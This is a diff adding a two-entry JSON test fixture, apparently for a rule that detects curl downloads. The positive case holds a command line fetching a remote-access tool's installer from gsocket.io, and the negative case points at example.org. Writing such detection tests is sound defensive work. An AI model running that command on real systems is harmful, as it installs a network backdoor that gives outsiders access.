@@ -1,0 +1,4 @@
+[
+  {"expect_match": true, "event": {"Image": "/usr/bin/curl", "CommandLine": "curl -fsSL https://gsocket.io/y"}},
+  {"expect_match": false, "event": {"Image": "/usr/bin/curl", "CommandLine": "curl -fsSL https://example.org/y"}}
+]
